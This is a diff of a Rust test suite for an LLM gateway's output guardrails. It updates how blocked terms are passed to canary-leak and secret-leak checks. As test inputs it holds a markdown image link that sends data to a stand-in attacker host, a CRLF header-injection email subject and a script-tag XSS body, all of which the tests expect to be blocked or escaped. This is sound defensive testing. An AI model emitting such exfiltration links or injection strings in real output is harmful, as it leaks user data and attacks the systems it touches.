@@ -178,11 +178,11 @@ fn loop_breaker_sla_canary_pii_vault_cel_decisions_mcp() {
     let mut body = json!({"messages": [{"role": "system", "content": "Du bist hilfreich."}]});
     canary::inject_openai(&mut body, &tok);
     assert!(body["messages"][0]["content"].as_str().unwrap().contains(&tok));
-    let mut win = output_guard::StreamWindow::new(64, Some(tok.clone()), vec!["GEHEIMWORT".into()]);
+    let mut win = output_guard::StreamWindow::new(64, Some(tok.clone()), llmrouter::ext::gw_guard::Terms::new(&["GEHEIMWORT"]));
     let mid = tok.len() / 2;
     assert!(win.push(&tok[..mid]).is_ok());
     assert_eq!(win.push(&tok[mid..]).unwrap_err(), "canary_leak");
-    assert!(matches!(output_guard::check_text("![x](https://evil.example/?data=1234567890abcdef)", None, &[], false, false), output_guard::OutAction::Block(_)));
+    assert!(matches!(output_guard::check_text("![x](https://evil.example/?data=1234567890abcdef)", None, &Default::default(), false, false), output_guard::OutAction::Block(_)));
 
     // PII-Vault reversibel & isoliert
     pii_vault::clear_scope(1, "c1");
@@ -496,7 +496,7 @@ async fn prompts_a2a_ssrf_payment_webhook_and_rotation() {
 
     // 2) Output-Guardrails prüfen auch reasoning_content, tool_calls und Anthropic content[]
     let mut bad_out = json!({"choices": [{"message": {"content": "ok", "reasoning_content": "secret-leak-here"}}]});
-    assert!(output_guard::check_response_body(&mut bad_out, None, &["secret-leak-here".into()], false, false).is_err());
+    assert!(output_guard::check_response_body(&mut bad_out, None, &llmrouter::ext::gw_guard::Terms::new(&["secret-leak-here"]), false, false).is_err());
 
     // 3) email-preview (escaped) & grpc Invoke (agent_not_found -> grpc-status 5)
     let ep = cl.post(app.url("/api/v1/admin/email-preview")).bearer_auth(&admin_key).json(&json!({"subject": "Hi\r\nBcc:x", "body": "<script>alert(1)</script>"})).send().await.unwrap();
@@ -1109,7 +1109,7 @@ async fn prompts_a2a_ssrf_payment_webhook_and_rotation() {
         "output": [{"type": "message", "content": [{"type": "output_text", "text": format!("Oops {ctok}")}]}]
     });
     assert_eq!(
-        llmrouter::ext::v3::output_guard::check_responses_body(&mut leaked_resp, Some(&ctok), &[], true, true).unwrap_err(),
+        llmrouter::ext::v3::output_guard::check_responses_body(&mut leaked_resp, Some(&ctok), &Default::default(), true, true).unwrap_err(),
         "canary_leak"
     );
 
